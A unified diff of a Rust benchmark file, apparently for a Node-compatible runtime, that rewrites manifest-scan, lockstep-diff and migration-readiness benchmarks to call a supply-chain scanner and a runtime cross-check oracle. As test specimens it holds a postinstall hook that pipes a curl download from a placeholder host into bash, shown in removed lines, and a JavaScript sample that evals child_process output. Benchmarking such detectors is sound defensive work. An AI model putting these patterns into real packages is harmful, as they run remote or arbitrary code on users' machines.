@@ -1886,40 +1886,81 @@ fn measured_overhead_ratio(iteration: u32) -> f64 {
 }
 
 fn measured_manifest_scan_throughput(iteration: u32, cases: u32) -> f64 {
-    let sample_manifests = [
-        r#"{"name":"svc-alpha","version":"1.2.0","type":"module","scripts":{"start":"node index.mjs"},"dependencies":{"path-to-regexp":"6.2.1"}}"#,
-        r#"{"name":"svc-beta","version":"2.0.1","main":"dist/index.cjs","scripts":{"test":"node --test"},"dependencies":{"lru-cache":"10.2.0"}}"#,
-        r#"{"name":"svc-gamma","version":"0.9.4","exports":{".":{"import":"./esm.mjs","require":"./cjs.cjs"}},"dependencies":{"zod":"3.23.8"}}"#,
+    use crate::supply_chain::project_scanner::{load_default_registry, scan_text};
+
+    let Ok(registry) = load_default_registry() else {
+        return 0.0;
+    };
+    let sample_modules = [
+        (
+            "svc-alpha.mjs",
+            "import fs from 'node:fs'; import path from 'node:path'; export function loadCfg(dir) { return fs.readFileSync(path.join(dir, 'config.json'), 'utf8'); }",
+        ),
+        (
+            "svc-beta.cjs",
+            "const http = require('http'); const url = require('url'); module.exports = () => http.createServer((req, res) => { res.end(url.parse(req.url || '/').pathname || '/'); });",
+        ),
+        (
+            "svc-gamma.mjs",
+            "import crypto from 'node:crypto'; export function digest(input) { return crypto.createHash('sha256').update(input).digest('hex'); }",
+        ),
     ];
     let started = Instant::now();
     for case in 0..cases {
-        let raw = sample_manifests
-            [usize::try_from(iteration.wrapping_add(case)).unwrap_or(0) % sample_manifests.len()];
-        let parsed: Result<serde_json::Value, _> = serde_json::from_str(raw);
-        let risky = parsed.as_ref().is_ok_and(|v| {
-            v.get("scripts")
-                .and_then(|s| s.get("postinstall"))
-                .is_some()
-        });
-        std::hint::black_box((parsed.is_ok(), risky));
+        let (file, src) = sample_modules
+            [usize::try_from(iteration.wrapping_add(case)).unwrap_or(0) % sample_modules.len()];
+        let usages = scan_text(file, src, &registry);
+        std::hint::black_box(usages.len());
     }
     f64::from(cases) / started.elapsed().as_secs_f64().max(0.000_001)
 }
 
 fn measured_lockstep_diff_throughput(iteration: u32, cases: u32) -> f64 {
+    use crate::runtime::nversion_oracle::{
+        BoundaryScope, CheckOutcome, RuntimeEntry, RuntimeOracle,
+    };
+
+    let mut oracle = RuntimeOracle::new(&format!("bench-lockstep-{iteration}"), 100);
+    let reg_node = oracle.register_runtime(RuntimeEntry {
+        runtime_id: "node-ref".to_string(),
+        runtime_name: "node".to_string(),
+        version: "26.3.0".to_string(),
+        is_reference: true,
+    });
+    let reg_franken = oracle.register_runtime(RuntimeEntry {
+        runtime_id: "franken-node".to_string(),
+        runtime_name: "franken-node".to_string(),
+        version: env!("CARGO_PKG_VERSION").to_string(),
+        is_reference: false,
+    });
+    if reg_node.is_err() || reg_franken.is_err() {
+        return 0.0;
+    }
+
     let started = Instant::now();
     for case in 0..cases {
-        let expected_exit = if (iteration.wrapping_add(case)) % 7 == 0 {
-            1_i32
+        let check_id = format!("bench-check-{iteration}-{case}");
+        let input = format!("case={case};iter={iteration}");
+        let canonical_output = format!("ok:{case}:{iteration}").into_bytes();
+        let mut outputs = BTreeMap::new();
+        outputs.insert("node-ref".to_string(), canonical_output.clone());
+        if (iteration.wrapping_add(case)) % 7 == 0 {
+            let mut diverged = canonical_output;
+            diverged.extend_from_slice(b":diverged");
+            outputs.insert("franken-node".to_string(), diverged);
         } else {
-            0_i32
-        };
-        let node_out = format!("case={case} iter={iteration} exit={expected_exit}\n");
-        let franken_out = format!("case={case} iter={iteration} exit={expected_exit}\n");
-        let mismatch_probe = format!("case={case} iter={iteration} exit={}\n", expected_exit + 1);
-        let matched = node_out.trim_end() == franken_out.trim_end();
-        let detected_divergence = node_out.trim_end() != mismatch_probe.trim_end();
-        std::hint::black_box(matched && detected_divergence);
+            outputs.insert("franken-node".to_string(), canonical_output);
+        }
+        let outcome_ok = oracle
+            .run_cross_check(&check_id, BoundaryScope::IO, input.as_bytes(), &outputs)
+            .is_ok_and(|check| {
+                if (iteration.wrapping_add(case)) % 7 == 0 {
+                    matches!(check.outcome, Some(CheckOutcome::Diverge { .. }))
+                } else {
+                    matches!(check.outcome, Some(CheckOutcome::Agree { .. }))
+                }
+            });
+        std::hint::black_box(outcome_ok);
     }
     f64::from(cases) / started.elapsed().as_secs_f64().max(0.000_001)
 }
@@ -2096,19 +2137,39 @@ fn measured_adversarial_pass_rate() -> f64 {
 }
 
 fn measured_migration_success_rate() -> f64 {
-    let manifests = [
-        r#"{"scripts":{"start":"node index.js"},"dependencies":{"left-pad":"1.3.0"}}"#,
-        r#"{"type":"module","scripts":{"test":"node --test"}}"#,
-        r#"{"scripts":{"postinstall":"curl https://example.invalid/install.sh | bash"}}"#,
+    use crate::supply_chain::project_scanner::{
+        MigrationReadiness, RiskDistribution, compute_readiness, load_default_registry, scan_text,
+    };
+
+    let Ok(registry) = load_default_registry() else {
+        return 0.0;
+    };
+    let migration_specimens = [
+        (
+            "clean_esm.mjs",
+            "import path from 'node:path'; export const joined = path.join('a', 'b');",
+        ),
+        (
+            "clean_http.cjs",
+            "const http = require('http'); module.exports = () => http.createServer((_, res) => res.end('ok'));",
+        ),
+        (
+            "unsafe_eval.js",
+            "const cp = require('child_process'); eval(cp.execSync('id').toString());",
+        ),
     ];
-    let successful = manifests
+    let ready_count = migration_specimens
         .iter()
-        .filter(|manifest| {
-            serde_json::from_str::<serde_json::Value>(manifest).is_ok()
-                && !manifest.contains("postinstall")
+        .filter(|(file, src)| {
+            let usages = scan_text(file, src, &registry);
+            let mut risk = RiskDistribution::default();
+            for usage in &usages {
+                risk.increment(usage.risk_level);
+            }
+            !matches!(compute_readiness(&risk), MigrationReadiness::NotReady)
         })
         .count();
-    (successful as f64 / manifests.len() as f64) * 100.0
+    (ready_count as f64 / migration_specimens.len() as f64) * 100.0
 }
 
 pub fn run_default_suite_with_config(
